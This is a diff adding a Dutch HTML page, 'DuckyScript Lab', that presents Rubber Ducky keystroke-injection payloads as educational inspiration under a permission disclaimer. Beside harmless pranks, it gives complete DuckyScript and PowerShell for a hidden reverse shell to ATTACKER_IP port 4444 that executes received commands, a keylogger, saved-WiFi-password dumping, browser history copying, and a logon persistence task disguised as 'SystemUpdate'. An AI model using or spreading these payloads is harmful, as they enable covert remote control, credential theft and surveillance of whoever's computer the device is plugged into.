@@ -1,0 +1,743 @@
+<!DOCTYPE html>
+<html lang="nl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>DuckyScript Payload Inspiratie</title>
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&family=Space+Mono:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        :root {
+            --terminal-bg: #0a0e1a;
+            --terminal-dark: #050810;
+            --terminal-green: #00ff88;
+            --terminal-cyan: #00d4ff;
+            --terminal-yellow: #ffeb3b;
+            --terminal-red: #ff4757;
+            --terminal-purple: #c084fc;
+            --text-primary: #e0e0e0;
+            --text-muted: #7a8090;
+            --card-bg: rgba(15, 23, 42, 0.8);
+            --glow: rgba(0, 255, 136, 0.3);
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'JetBrains Mono', 'Space Mono', monospace;
+            background: var(--terminal-bg);
+            color: var(--text-primary);
+            line-height: 1.6;
+            overflow-x: hidden;
+            min-height: 100vh;
+        }
+
+        /* Animated background grid */
+        body::before {
+            content: '';
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: 
+                linear-gradient(90deg, rgba(0, 255, 136, 0.03) 1px, transparent 1px),
+                linear-gradient(rgba(0, 255, 136, 0.03) 1px, transparent 1px);
+            background-size: 50px 50px;
+            animation: gridScroll 20s linear infinite;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        @keyframes gridScroll {
+            0% { transform: translate(0, 0); }
+            100% { transform: translate(50px, 50px); }
+        }
+
+        /* Glowing orbs in background */
+        body::after {
+            content: '';
+            position: fixed;
+            top: -50%;
+            left: -50%;
+            width: 200%;
+            height: 200%;
+            background: 
+                radial-gradient(circle at 20% 30%, rgba(0, 255, 136, 0.1) 0%, transparent 50%),
+                radial-gradient(circle at 80% 70%, rgba(0, 212, 255, 0.08) 0%, transparent 50%),
+                radial-gradient(circle at 50% 50%, rgba(192, 132, 252, 0.05) 0%, transparent 50%);
+            animation: orbFloat 30s ease-in-out infinite;
+            pointer-events: none;
+            z-index: 0;
+        }
+
+        @keyframes orbFloat {
+            0%, 100% { transform: translate(0, 0) rotate(0deg); }
+            33% { transform: translate(10%, -10%) rotate(120deg); }
+            66% { transform: translate(-10%, 10%) rotate(240deg); }
+        }
+
+        .container {
+            max-width: 1400px;
+            margin: 0 auto;
+            padding: 2rem;
+            position: relative;
+            z-index: 1;
+        }
+
+        header {
+            text-align: center;
+            padding: 3rem 0;
+            margin-bottom: 3rem;
+            position: relative;
+        }
+
+        .logo {
+            font-size: 3.5rem;
+            font-weight: 700;
+            background: linear-gradient(135deg, var(--terminal-green) 0%, var(--terminal-cyan) 100%);
+            -webkit-background-clip: text;
+            -webkit-text-fill-color: transparent;
+            background-clip: text;
+            text-shadow: 0 0 30px var(--glow);
+            animation: titlePulse 3s ease-in-out infinite;
+            margin-bottom: 0.5rem;
+            letter-spacing: -2px;
+        }
+
+        @keyframes titlePulse {
+            0%, 100% { filter: brightness(1); }
+            50% { filter: brightness(1.2); }
+        }
+
+        .subtitle {
+            color: var(--text-muted);
+            font-size: 1.1rem;
+            font-weight: 400;
+        }
+
+        .warning-banner {
+            background: rgba(255, 235, 59, 0.1);
+            border: 2px solid var(--terminal-yellow);
+            border-radius: 12px;
+            padding: 1.5rem;
+            margin-bottom: 3rem;
+            display: flex;
+            align-items: center;
+            gap: 1rem;
+            animation: slideIn 0.6s ease-out;
+        }
+
+        @keyframes slideIn {
+            from {
+                opacity: 0;
+                transform: translateY(-20px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .warning-icon {
+            font-size: 2rem;
+            flex-shrink: 0;
+        }
+
+        .warning-text {
+            color: var(--terminal-yellow);
+            font-size: 0.95rem;
+        }
+
+        .filter-section {
+            display: flex;
+            gap: 1rem;
+            margin-bottom: 2rem;
+            flex-wrap: wrap;
+        }
+
+        .filter-btn {
+            background: var(--card-bg);
+            border: 2px solid var(--text-muted);
+            color: var(--text-primary);
+            padding: 0.75rem 1.5rem;
+            border-radius: 8px;
+            cursor: pointer;
+            font-family: inherit;
+            font-size: 0.9rem;
+            font-weight: 700;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .filter-btn:hover {
+            border-color: var(--terminal-green);
+            color: var(--terminal-green);
+            box-shadow: 0 0 20px rgba(0, 255, 136, 0.3);
+            transform: translateY(-2px);
+        }
+
+        .filter-btn.active {
+            background: var(--terminal-green);
+            color: var(--terminal-dark);
+            border-color: var(--terminal-green);
+            box-shadow: 0 0 20px var(--glow);
+        }
+
+        .payloads-grid {
+            display: grid;
+            grid-template-columns: repeat(auto-fill, minmax(380px, 1fr));
+            gap: 2rem;
+            margin-top: 2rem;
+        }
+
+        .payload-card {
+            background: var(--card-bg);
+            border: 2px solid rgba(255, 255, 255, 0.1);
+            border-radius: 16px;
+            padding: 2rem;
+            transition: all 0.4s cubic-bezier(0.4, 0, 0.2, 1);
+            backdrop-filter: blur(10px);
+            position: relative;
+            overflow: hidden;
+            animation: cardFadeIn 0.6s ease-out backwards;
+        }
+
+        @keyframes cardFadeIn {
+            from {
+                opacity: 0;
+                transform: translateY(30px);
+            }
+            to {
+                opacity: 1;
+                transform: translateY(0);
+            }
+        }
+
+        .payload-card:hover {
+            border-color: var(--terminal-green);
+            transform: translateY(-8px);
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.4), 0 0 30px var(--glow);
+        }
+
+        .payload-card::before {
+            content: '';
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 4px;
+            background: linear-gradient(90deg, var(--terminal-green), var(--terminal-cyan));
+            opacity: 0;
+            transition: opacity 0.3s ease;
+        }
+
+        .payload-card:hover::before {
+            opacity: 1;
+        }
+
+        .category-badge {
+            display: inline-block;
+            padding: 0.4rem 0.8rem;
+            border-radius: 6px;
+            font-size: 0.75rem;
+            font-weight: 700;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+            margin-bottom: 1rem;
+        }
+
+        .badge-beginner { background: rgba(0, 255, 136, 0.2); color: var(--terminal-green); }
+        .badge-intermediate { background: rgba(0, 212, 255, 0.2); color: var(--terminal-cyan); }
+        .badge-advanced { background: rgba(255, 71, 87, 0.2); color: var(--terminal-red); }
+
+        .difficulty-badge {
+            display: inline-block;
+            padding: 0.4rem 0.8rem;
+            border-radius: 6px;
+            font-size: 0.75rem;
+            font-weight: 700;
+            margin-left: 0.5rem;
+        }
+
+        .diff-easy { background: rgba(0, 255, 136, 0.15); color: var(--terminal-green); }
+        .diff-medium { background: rgba(255, 235, 59, 0.15); color: var(--terminal-yellow); }
+        .diff-hard { background: rgba(255, 71, 87, 0.15); color: var(--terminal-red); }
+
+        .payload-title {
+            font-size: 1.4rem;
+            font-weight: 700;
+            color: var(--terminal-green);
+            margin-bottom: 0.75rem;
+            line-height: 1.3;
+        }
+
+        .payload-description {
+            color: var(--text-muted);
+            margin-bottom: 1.5rem;
+            font-size: 0.9rem;
+            line-height: 1.6;
+        }
+
+        .payload-features {
+            list-style: none;
+            margin-bottom: 1.5rem;
+        }
+
+        .payload-features li {
+            padding: 0.5rem 0;
+            padding-left: 1.5rem;
+            position: relative;
+            color: var(--text-primary);
+            font-size: 0.85rem;
+        }
+
+        .payload-features li::before {
+            content: '▸';
+            position: absolute;
+            left: 0;
+            color: var(--terminal-cyan);
+            font-weight: 700;
+        }
+
+        .code-preview {
+            background: var(--terminal-dark);
+            border: 1px solid rgba(0, 255, 136, 0.2);
+            border-radius: 8px;
+            padding: 1rem;
+            margin-top: 1rem;
+            font-size: 0.8rem;
+            color: var(--terminal-green);
+            overflow-x: auto;
+            font-family: 'JetBrains Mono', monospace;
+        }
+
+        .code-preview code {
+            display: block;
+            white-space: pre;
+        }
+
+        .hidden {
+            display: none;
+        }
+
+        footer {
+            text-align: center;
+            padding: 3rem 0;
+            margin-top: 4rem;
+            color: var(--text-muted);
+            font-size: 0.9rem;
+            border-top: 1px solid rgba(255, 255, 255, 0.1);
+        }
+
+        footer a {
+            color: var(--terminal-cyan);
+            text-decoration: none;
+            transition: color 0.3s ease;
+        }
+
+        footer a:hover {
+            color: var(--terminal-green);
+        }
+
+        @media (max-width: 768px) {
+            .logo {
+                font-size: 2.5rem;
+            }
+
+            .payloads-grid {
+                grid-template-columns: 1fr;
+            }
+
+            .filter-section {
+                flex-direction: column;
+            }
+
+            .filter-btn {
+                width: 100%;
+            }
+        }
+
+        /* Stagger animation for cards */
+        .payload-card:nth-child(1) { animation-delay: 0.1s; }
+        .payload-card:nth-child(2) { animation-delay: 0.2s; }
+        .payload-card:nth-child(3) { animation-delay: 0.3s; }
+        .payload-card:nth-child(4) { animation-delay: 0.4s; }
+        .payload-card:nth-child(5) { animation-delay: 0.5s; }
+        .payload-card:nth-child(6) { animation-delay: 0.6s; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <header>
+            <h1 class="logo">🦆 DuckyScript Lab</h1>
+            <p class="subtitle">Educatieve Payload Inspiratie voor Rubber Ducky</p>
+        </header>
+
+        <div class="warning-banner">
+            <div class="warning-icon">⚠️</div>
+            <div class="warning-text">
+                <strong>BELANGRIJK:</strong> Deze payloads zijn uitsluitend bedoeld voor educatieve doeleinden en ethisch testen op systemen waar je toestemming voor hebt. Misbruik is illegaal en onethisch.
+            </div>
+        </div>
+
+        <div class="filter-section">
+            <button class="filter-btn active" data-filter="all">Alle</button>
+            <button class="filter-btn" data-filter="beginner">Beginner</button>
+            <button class="filter-btn" data-filter="intermediate">Intermediate</button>
+            <button class="filter-btn" data-filter="advanced">Advanced</button>
+        </div>
+
+        <div class="payloads-grid" id="payloadsGrid">
+            <!-- Payloads will be inserted here by JavaScript -->
+        </div>
+
+        <footer>
+            <p>Gemaakt voor educatieve doeleinden | Gebruik verantwoordelijk</p>
+            <p><a href="https://docs.hak5.org/hak5-usb-rubber-ducky/" target="_blank">Rubber Ducky Documentatie</a> | <a href="https://payloadstudio.hak5.org/" target="_blank">Payload Studio</a></p>
+        </footer>
+    </div>
+
+    <script>
+        const payloads = [
+            {
+                category: 'beginner',
+                difficulty: 'easy',
+                title: 'Hello World Prank',
+                description: 'Een eenvoudige payload die Kladblok opent en "Hello World!" typt. Perfect om te beginnen met DuckyScript.',
+                features: [
+                    'Opent Kladblok automatisch',
+                    'Typt een bericht',
+                    'Introduceert DELAY en STRING commands'
+                ],
+                code: `REM Hello World Payload
+DELAY 1000
+GUI r
+DELAY 500
+STRING notepad
+ENTER
+DELAY 1000
+STRING Hello World!
+ENTER
+STRING Dit is mijn eerste DuckyScript!`
+            },
+            {
+                category: 'beginner',
+                difficulty: 'easy',
+                title: 'WiFi Password Revealer',
+                description: 'Toont opgeslagen WiFi-wachtwoorden via de Windows command prompt. Leerzaam voor begrip van Windows netwerk commando\'s.',
+                features: [
+                    'Gebruikt netsh commando\'s',
+                    'Exporteert WiFi profielen',
+                    'Demonstreert CMD automatisering'
+                ],
+                code: `REM WiFi Password Viewer
+DELAY 1000
+GUI r
+DELAY 500
+STRING cmd
+ENTER
+DELAY 750
+STRING netsh wlan show profiles
+ENTER
+DELAY 500
+STRING netsh wlan show profile name="WIFI_NAME" key=clear
+ENTER`
+            },
+            {
+                category: 'beginner',
+                difficulty: 'medium',
+                title: 'System Info Grabber',
+                description: 'Verzamelt systeminformatie en slaat deze op in een tekstbestand. Ideaal om te leren over Windows systeemcommando\'s.',
+                features: [
+                    'Verzamelt OS, CPU, RAM info',
+                    'Gebruikt PowerShell',
+                    'Exporteert naar tekstbestand'
+                ],
+                code: `REM System Info Logger
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell
+ENTER
+DELAY 1500
+STRING Get-ComputerInfo | Out-File $env:TEMP\\sysinfo.txt
+ENTER
+DELAY 2000
+STRING notepad $env:TEMP\\sysinfo.txt
+ENTER`
+            },
+            {
+                category: 'intermediate',
+                difficulty: 'medium',
+                title: 'Desktop Background Changer',
+                description: 'Verandert de achtergrond van het bureaublad naar een specifieke afbeelding via PowerShell registry aanpassingen.',
+                features: [
+                    'PowerShell registry manipulation',
+                    'Download afbeelding van URL',
+                    'Past desktop achtergrond aan'
+                ],
+                code: `REM Wallpaper Changer
+GUI r
+DELAY 500
+STRING powershell -w hidden
+ENTER
+DELAY 1000
+STRING $url = "IMAGE_URL_HERE"
+ENTER
+STRING $path = "$env:TEMP\\wallpaper.jpg"
+ENTER
+STRING (New-Object System.Net.WebClient).DownloadFile($url, $path)
+ENTER
+STRING Set-ItemProperty -Path 'HKCU:\\Control Panel\\Desktop' -Name Wallpaper -Value $path
+ENTER
+STRING rundll32.exe user32.dll, UpdatePerUserSystemParameters
+ENTER`
+            },
+            {
+                category: 'intermediate',
+                difficulty: 'medium',
+                title: 'Fake Windows Update',
+                description: 'Toont een nepupdate scherm in volledig scherm. Gebruikt HTML en browser voor realistische effect.',
+                features: [
+                    'Full-screen browser payload',
+                    'HTML-based UI',
+                    'Leert over DOM manipulation'
+                ],
+                code: `REM Fake Update Screen
+GUI r
+DELAY 500
+STRING chrome --kiosk "https://fakeupdate.net/win10u"
+ENTER
+REM Of maak lokale HTML file
+REM met progressiebalk en Windows logo`
+            },
+            {
+                category: 'intermediate',
+                difficulty: 'hard',
+                title: 'Network Scanner',
+                description: 'Scant het lokale netwerk naar actieve apparaten met behulp van PowerShell. Educatief voor netwerk reconnaissance.',
+                features: [
+                    'IP range scanning',
+                    'PowerShell networking',
+                    'Exporteert resultaten naar CSV'
+                ],
+                code: `REM Network Scanner
+GUI r
+STRING powershell -w hidden
+ENTER
+DELAY 1000
+STRING 1..254 | ForEach-Object {
+ENTER
+STRING   $ip = "192.168.1.$_"
+ENTER
+STRING   if (Test-Connection -ComputerName $ip -Count 1 -Quiet) {
+ENTER
+STRING     "$ip is online" | Out-File -Append scan.txt
+ENTER
+STRING   }
+ENTER
+STRING }
+ENTER`
+            },
+            {
+                category: 'advanced',
+                difficulty: 'hard',
+                title: 'Keylogger (Educatief)',
+                description: 'Demonstreert een simpele keylogger in PowerShell. Alleen voor ethisch testen en educatieve analyse.',
+                features: [
+                    'Legt toetsaanslagen vast',
+                    'PowerShell API gebruik',
+                    'Schrijft naar hidden bestand'
+                ],
+                code: `REM Educational Keylogger
+REM ALLEEN VOOR EIGEN SYSTEEM TESTEN
+GUI r
+STRING powershell -w hidden
+ENTER
+DELAY 1000
+STRING $code = @"
+ENTER
+STRING Add-Type -Name APIs -Namespace Win32 -MemberDefinition '[DllImport("user32.dll", CharSet=CharSet.Auto)] public static extern short GetAsyncKeyState(int key);'
+ENTER
+STRING while($true) { Start-Sleep -Milliseconds 100; for($i=8;$i-le254;$i++) { if([Win32.APIs]::GetAsyncKeyState($i) -eq -32767) { Add-Content log.txt [char]$i } } }
+ENTER
+STRING "@
+ENTER`
+            },
+            {
+                category: 'advanced',
+                difficulty: 'hard',
+                title: 'Reverse Shell Setup',
+                description: 'Demonstreert een reverse shell payload. Zeer geavanceerd, alleen voor gecontroleerde lab omgevingen.',
+                features: [
+                    'PowerShell reverse shell',
+                    'Netwerk verbindingen',
+                    'Voor penetration testing training'
+                ],
+                code: `REM Reverse Shell (LAB ONLY)
+GUI r
+STRING powershell -w hidden
+ENTER
+DELAY 1000
+STRING $client = New-Object System.Net.Sockets.TCPClient('ATTACKER_IP',4444)
+ENTER
+STRING $stream = $client.GetStream()
+ENTER
+STRING [byte[]]$bytes = 0..65535|%{0}
+ENTER
+STRING while(($i = $stream.Read($bytes, 0, $bytes.Length)) -ne 0) {
+ENTER
+STRING   $data = (New-Object -TypeName System.Text.ASCIIEncoding).GetString($bytes,0,$i)
+ENTER
+STRING   $sendback = (iex $data 2>&1 | Out-String )
+ENTER
+STRING }
+ENTER`
+            },
+            {
+                category: 'beginner',
+                difficulty: 'easy',
+                title: 'Volume Prank',
+                description: 'Zet het volume op maximaal en speelt een geluid af. Een klassieke prank payload voor beginners.',
+                features: [
+                    'NirCmd tool demonstratie',
+                    'Volume control via command line',
+                    'Audio file playback'
+                ],
+                code: `REM Volume Max Prank
+DELAY 1000
+GUI r
+DELAY 500
+STRING powershell -w hidden
+ENTER
+DELAY 1000
+STRING [void] [System.Reflection.Assembly]::LoadWithPartialName("System.Windows.Forms")
+ENTER
+STRING for ($i = 0; $i -lt 50; $i++) { [System.Windows.Forms.SendKeys]::SendWait("{VOLUME_UP}") }
+ENTER
+STRING Start-Process "C:\\Windows\\Media\\Alarm01.wav"
+ENTER`
+            },
+            {
+                category: 'intermediate',
+                difficulty: 'medium',
+                title: 'Browser History Extractor',
+                description: 'Extraheert browser geschiedenis uit Chrome/Edge databases. Leerzaam voor forensisch begrip.',
+                features: [
+                    'SQLite database toegang',
+                    'Browser data locaties',
+                    'Forensische analyse basis'
+                ],
+                code: `REM Browser History Extractor
+GUI r
+STRING powershell
+ENTER
+DELAY 1000
+STRING $chromeHistory = "$env:LOCALAPPDATA\\Google\\Chrome\\User Data\\Default\\History"
+ENTER
+STRING Copy-Item $chromeHistory "$env:TEMP\\history_backup"
+ENTER
+STRING Get-Content "$env:TEMP\\history_backup" | Select-String -Pattern "http" > history.txt
+ENTER`
+            },
+            {
+                category: 'advanced',
+                difficulty: 'hard',
+                title: 'Persistence Mechanism',
+                description: 'Demonstreert hoe malware persistentie creëert via registry run keys. Voor verdediging training.',
+                features: [
+                    'Registry auto-start keys',
+                    'Scheduled tasks',
+                    'Persistence technieken herkennen'
+                ],
+                code: `REM Persistence Demo (Educational)
+GUI r
+STRING powershell -w hidden
+ENTER
+DELAY 1000
+STRING $script = "$env:TEMP\\persist.ps1"
+ENTER
+STRING Set-Content $script 'Write-Host "Persistent Script"'
+ENTER
+STRING $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-File $script"
+ENTER
+STRING $trigger = New-ScheduledTaskTrigger -AtLogon
+ENTER
+STRING Register-ScheduledTask -TaskName "SystemUpdate" -Action $action -Trigger $trigger
+ENTER`
+            },
+            {
+                category: 'beginner',
+                difficulty: 'easy',
+                title: 'Rick Roll Payload',
+                description: 'De klassieke Rick Roll - opent de browser naar een Rick Astley video. Perfect eerste project!',
+                features: [
+                    'Browser automation',
+                    'URL opening',
+                    'Fun introduction to payloads'
+                ],
+                code: `REM Rick Roll Classic
+DELAY 1000
+GUI r
+DELAY 500
+STRING https://www.youtube.com/watch?v=dQw4w9WgXcQ
+ENTER
+REM Never gonna give you up!`
+            }
+        ];
+
+        const grid = document.getElementById('payloadsGrid');
+        const filterBtns = document.querySelectorAll('.filter-btn');
+
+        function renderPayloads(filter = 'all') {
+            grid.innerHTML = '';
+            
+            const filtered = filter === 'all' 
+                ? payloads 
+                : payloads.filter(p => p.category === filter);
+
+            filtered.forEach((payload, index) => {
+                const card = document.createElement('div');
+                card.className = 'payload-card';
+                card.style.animationDelay = `${index * 0.1}s`;
+                
+                const categoryClass = `badge-${payload.category}`;
+                const difficultyClass = `diff-${payload.difficulty}`;
+                
+                card.innerHTML = `
+                    <span class="category-badge ${categoryClass}">${payload.category}</span>
+                    <span class="difficulty-badge ${difficultyClass}">${payload.difficulty}</span>
+                    <h3 class="payload-title">${payload.title}</h3>
+                    <p class="payload-description">${payload.description}</p>
+                    <ul class="payload-features">
+                        ${payload.features.map(f => `<li>${f}</li>`).join('')}
+                    </ul>
+                    <div class="code-preview">
+                        <code>${payload.code}</code>
+                    </div>
+                `;
+                
+                grid.appendChild(card);
+            });
+        }
+
+        filterBtns.forEach(btn => {
+            btn.addEventListener('click', () => {
+                filterBtns.forEach(b => b.classList.remove('active'));
+                btn.classList.add('active');
+                renderPayloads(btn.dataset.filter);
+            });
+        });
+
+        // Initial render
+        renderPayloads();
+    </script>
+</body>
+</html>
